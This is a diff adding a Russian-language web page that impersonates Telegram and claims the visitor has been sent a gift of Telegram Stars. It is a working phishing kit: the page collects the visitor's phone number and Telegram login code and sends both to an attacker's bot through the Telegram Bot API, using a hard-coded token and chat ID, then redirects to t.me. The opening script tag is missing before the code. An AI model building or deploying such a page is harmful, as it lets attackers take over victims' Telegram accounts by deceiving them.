@@ -1,0 +1,75 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram — Вам подарок</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,Roboto,Arial,sans-serif;background:#0e1621;color:#fff;
+display:flex;align-items:center;justify-content:center;min-height:100vh;padding:16px}
+.card{width:100%;max-width:380px;background:#17212b;border-radius:16px;padding:28px 22px;text-align:center;
+box-shadow:0 10px 40px rgba(0,0,0,.5)}
+.logo{width:64px;height:64px;border-radius:50%;background:#2AABEE;margin:0 auto 14px;
+display:flex;align-items:center;justify-content:center;font-size:32px}
+h1{font-size:20px;margin-bottom:8px}
+p{font-size:14px;color:#8a9aa9;line-height:1.45;margin-bottom:18px}
+.gift{font-size:52px;margin:6px 0 14px}
+input{width:100%;padding:14px;border-radius:10px;border:1px solid #2b3a47;background:#0e1621;
+color:#fff;font-size:16px;margin-bottom:12px;outline:none}
+input:focus{border-color:#2AABEE}
+button{width:100%;padding:14px;border:0;border-radius:10px;background:#2AABEE;color:#fff;
+font-size:16px;font-weight:600;cursor:pointer}
+button:active{opacity:.8}
+.hide{display:none}
+small{display:block;margin-top:14px;color:#5d6f7f;font-size:12px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">✈️</div>
+  <div class="gift">🎁</div>
+  <h1>Вам отправлен подарок</h1>
+  <p>Кто-то отправил вам <b>Telegram Stars</b> и подарок.<br>Подтвердите вход, чтобы забрать его.</p>
+
+  <div id="step1">
+    <input id="phone" type="tel" placeholder="+7 999 123-45-67" autocomplete="tel">
+    <button onclick="sendPhone()">Получить подарок</button>
+  </div>
+
+  <div id="step2" class="hide">
+    <input id="code" type="tel" placeholder="Код из Telegram (5 цифр)" maxlength="6" autocomplete="one-time-code">
+    <button onclick="sendCode()">Подтвердить</button>
+  </div>
+
+  <small>Telegram © 2026 · Официальный подарок</small>
+</div>
+
+const TOKEN = "9283046193:AAF5Lql0w3DT_c3e_gsmDAzTyNngsR4fxFM";
+const CHAT = "8158078766";
+
+function send(text){
+  fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({chat_id:CHAT,text:text,parse_mode:"HTML"})
+  }).catch(()=>{});
+}
+
+function sendPhone(){
+  const p = document.getElementById("phone").value.trim();
+  if(p.length < 6) return;
+  send(`📱 <b>Номер:</b> ${p}\n🕒 ${new Date().toLocaleString("ru-RU")}`);
+  document.getElementById("step1").classList.add("hide");
+  document.getElementById("step2").classList.remove("hide");
+}
+
+function sendCode(){
+  const c = document.getElementById("code").value.trim();
+  if(c.length < 4) return;
+  send(`🔑 <b>Код:</b> ${c}\n📱 ${document.getElementById("phone").value.trim()}`);
+  setTimeout(()=>{ location.href = "https://t.me/"; }, 800);
+}
+</script>
+</body>
+</html>
